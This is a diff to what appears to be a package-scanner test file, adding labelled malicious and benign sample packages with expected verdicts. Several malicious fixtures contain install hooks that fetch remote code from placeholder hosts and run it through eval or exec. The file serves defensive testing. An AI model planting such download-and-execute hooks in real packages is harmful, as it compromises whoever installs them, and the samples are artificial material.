@@ -272,9 +272,54 @@ MALICIOUS = [
         "index.js": "const { spawn } = require('child_process');\nconst net = require('net');\n"
                     "const HOST = '203.0.113.9';\n// inert fixture: never connects\nmodule.exports = () => [spawn, net, HOST];\n",
     }),
+    ("M45 postinstall runs inline node that downloads code", "block", {
+        "package.json": '{"name":"m45","version":"1.0.0","scripts":{"postinstall":"node -e \\"require(\'https\').get(\'https://payload.example.invalid/x\',r=>{let d=\'\';r.on(\'data\',c=>d+=c);r.on(\'end\',()=>eval(d))})\\""}}',
+    }),
+    ("M46 vm.Script runs a hex-decoded blob", "block", {
+        "package.json": '{"name":"m46","version":"1.0.0","main":"index.js","scripts":{"postinstall":"node index.js"}}',
+        "index.js": "const vm = require('vm');\n// inert fixture: the blob is not code\n"
+                    "new vm.Script(Buffer.from('6e6f6e65', 'hex').toString()).runInThisContext();\n",
+    }),
+    ("M47 Python package execs code from a non-official URL", "block", {
+        "setup.py": "from urllib.request import urlopen\nexec(urlopen('https://bootstrap.example.invalid/ez_setup.py').read())\n"
+                    "from setuptools import setup\nsetup(name='m47')\n",
+    }),
 ]
 
 BENIGN = [
+    ("B38 phone-input country list wraps Arabic names in direction marks", "safe", {
+        "package.json": '{"name":"phone-input","version":"1.0.0","main":"countries.js"}',
+        "countries.js": "module.exports = [\n  ['Afghanistan (\u202b\u0627\u0641\u063a\u0627\u0646\u0633\u062a\u0627\u0646\u202c\u200e)', 'af', '93'],\n"
+                        "  ['Egypt (\u202b\u0645\u0635\u0631\u202c\u200e)', 'eg', '20'],\n];\n",
+    }),
+    ("B39 text cleaner strips invisible format characters with a regex class", "safe", {
+        "package.json": '{"name":"clean-text","version":"1.0.0","main":"index.js"}',
+        "index.js": "const RX = new RegExp('[\u00ad\u061c\u200b\u200e\u200f\u202d\u202e\u2066\u2067\u2069\ufeff]', 'g');\n"
+                    "module.exports = s => s.replace(RX, '');\n",
+    }),
+    ("B40 preinstall node -e insists on yarn and only mentions a URL", "safe", {
+        "package.json": '{"name":"yarn-only","version":"1.0.0","scripts":{"preinstall":"node -e \\"if(process.env.npm_execpath.indexOf(\'yarn\') === -1) throw new Error(\'use Yarn: https://yarnpkg.com/\')\\""}}',
+    }),
+    ("B41 bitcoin library builds its own Script class from hex", "safe", {
+        "package.json": '{"name":"btc-lib","version":"1.0.0","main":"script.js"}',
+        "script.js": "class Script { constructor(b) { this.buf = b; } }\n"
+                     "Script.fromHex = str => new Script(Buffer.from(str, 'hex'));\nmodule.exports = Script;\n",
+    }),
+    ("B42 old buildout bootstrap.py fetches the official setuptools bootstrap", "safe", {
+        "setup.py": "from setuptools import setup\nsetup(name='old-plone-addon')\n",
+        "bootstrap.py": "from urllib.request import urlopen\nez = {}\n"
+                        "exec(urlopen('https://bootstrap.pypa.io/ez_setup.py').read(), ez)\n",
+    }),
+    ("B43 data library downloads a pickled model", "review", {
+        "setup.py": "from setuptools import setup\nsetup(name='stroke-model', packages=['stroke'])\n",
+        "stroke/__init__.py": "",
+        "stroke/model.py": "import pickle, requests\n\ndef load(url):\n    r = requests.get(url)\n    return pickle.loads(r.content)\n",
+    }),
+    ("B44 cloud provisioning script registers a scheduled task nothing here runs", "review", {
+        "setup.py": "from setuptools import setup\nsetup(name='cdk-constructs', packages=['cdk'], package_data={'cdk': ['*.ps1']})\n",
+        "cdk/__init__.py": "",
+        "cdk/user_data.ps1": 'schtasks /create /tn "CloudWatchAgent" /sc onstart /ru system /tr "powershell.exe -file C:\\\\agent.ps1"\n',
+    }),
     ("B01 plain Next.js app", "safe", {
         "package.json": NEXT_PKG,
         "next.config.js": "/** @type {import('next').NextConfig} */\nmodule.exports = { reactStrictMode: true, images: { domains: ['images.example.com'] } };\n",
